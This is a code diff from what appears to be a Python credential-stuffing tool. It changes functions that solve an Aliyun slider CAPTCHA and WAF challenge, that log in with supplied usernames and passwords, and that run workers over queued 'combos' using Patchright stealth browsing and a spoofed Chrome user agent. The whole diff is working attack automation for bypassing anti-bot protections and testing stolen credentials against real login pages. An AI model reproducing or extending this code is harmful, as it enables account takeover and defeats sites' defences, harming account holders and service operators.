@@ -2781,7 +2781,9 @@ async def _solve_waf_impl(page, ctx, drag_lock: asyncio.Lock | None = None, brin
     page.on("response", _on_waf_resp)
     try:
         def _next_mult(cur_m: float, vc: str = '') -> float:
-            if vc == 'F015' or (not vc and _USING_PATCHRIGHT):
+            if _USING_PATCHRIGHT:
+                return 1.04 if cur_m <= 1.0 else 1.0
+            if vc == 'F015':
                 return 1.04
             return 1.04 if cur_m < 1.0 else 0.96
 
@@ -2796,10 +2798,22 @@ async def _solve_waf_impl(page, ctx, drag_lock: asyncio.Lock | None = None, brin
                     cur_box = await page.evaluate(_SLIDER_BOX_JS)
                     stuck_right = bool(cur_box and cur_box.get('tx') is not None and (cur_box['x'] - cur_box['tx']) > 25)
                     if cur_box is None or stuck_right or _USING_PATCHRIGHT:
-                        await page.evaluate("""(stuckRight) => {
-                            const rf = document.querySelector('#aliyunCaptcha-sliding-refresh, #aliyunCaptcha-btn-refresh, #aliyunCaptcha-sliding-fail-text, [id*="refresh"], [class*="refresh"], .aliyunCaptcha-refresh, .nc_iconfont, #aliyunCaptcha-sliding-body');
-                            if (rf && (stuckRight || (document.body.innerText || '').includes('Verification failed'))) rf.click();
-                        }""", bool(cur_box is None or stuck_right))
+                        _clicked_trusted = False
+                        if hasattr(page, 'locator'):
+                            for _rsel in ('#aliyunCaptcha-sliding-refresh', '#aliyunCaptcha-sliding-fail-text', '#aliyunCaptcha-btn-refresh'):
+                                try:
+                                    _rloc = page.locator(_rsel).first
+                                    if await _rloc.count() > 0:
+                                        await _rloc.click(timeout=1200)
+                                        _clicked_trusted = True
+                                        break
+                                except Exception:
+                                    pass
+                        if not _clicked_trusted:
+                            await page.evaluate("""(stuckRight) => {
+                                const rf = document.querySelector('#aliyunCaptcha-sliding-refresh, #aliyunCaptcha-btn-refresh, #aliyunCaptcha-sliding-fail-text, [id*="refresh"], [class*="refresh"], .aliyunCaptcha-refresh, .nc_iconfont, #aliyunCaptcha-sliding-body');
+                                if (rf && (stuckRight || (document.body.innerText || '').includes('Verification failed'))) rf.click();
+                            }""", bool(cur_box is None or stuck_right))
                         refreshed_box = None
                         for _ in range(18):
                             await asyncio.sleep(0.25)
@@ -4856,6 +4870,9 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
             email_input = await page.query_selector('input[type="text"], input[type="email"]') or inputs[0]
             pwd_input = await page.query_selector('input[type="password"]') or inputs[1]
             if _USING_PATCHRIGHT:
+                if hasattr(page, 'wait_for_load_state'):
+                    with contextlib.suppress(Exception):
+                        await page.wait_for_load_state('networkidle', timeout=5000)
                 await email_input.fill(user)
                 await pwd_input.fill(passw)
                 await asyncio.sleep(0.05)
@@ -7077,10 +7094,10 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                         b = await ensure_browser(force_relaunch=True, stale_browser=b)
                 cur_browser = b
 
-                ctx_opts = {
-                    'has_touch': bool(_PLAT['is_android'] or _PLAT['is_termux_native']),
-                    'service_workers': 'block',
-                }
+                ctx_opts = {}
+                if not _USING_PATCHRIGHT:
+                    ctx_opts['has_touch'] = bool(_PLAT['is_android'] or _PLAT['is_termux_native'])
+                    ctx_opts['service_workers'] = 'block'
                 if _USING_PATCHRIGHT_LINUX:
                     _cmaj = _detect_chrome_major(_find_google_chrome() or 'google-chrome')
                     ctx_opts['user_agent'] = f"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/{_cmaj}.0.0.0 Safari/537.36"
